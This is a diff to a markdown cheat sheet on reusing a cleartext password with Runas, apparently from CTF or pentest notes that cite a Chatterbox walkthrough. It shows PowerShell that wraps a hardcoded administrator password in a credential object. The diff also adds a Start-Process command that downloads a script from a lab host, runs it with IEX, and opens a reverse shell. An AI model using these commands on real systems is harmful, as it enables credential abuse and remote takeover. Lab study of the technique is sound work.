@@ -18,4 +18,5 @@ Runas
 
 ## Sample usages - Reuse cleartext password of another account
 * https://thecyberjedi.com/chatterbox/
-* Using powershell, store the credentials in $creds for the session `$passwd = ConvertTo-SecureString 'Welcome1!' -AsPlainText -Force;$creds = New-Object System.Management.Automation.PSCredential('administrator' $passwd)`
+* Using powershell, store the credentials in $creds for the session **`$passwd = ConvertTo-SecureString 'Welcome1!' -AsPlainText -Force;$creds = New-Object System.Management.Automation.PSCredential('administrator' $passwd)`**
+* A reverse shell can now be opened with the supplied credentials using the command **`Start-Process -FilePath "powershell" -argumentlist "IEX(New-Object Net.webClient).downloadString('http://<LAB IP>/writeup')" -Credential $creds`**
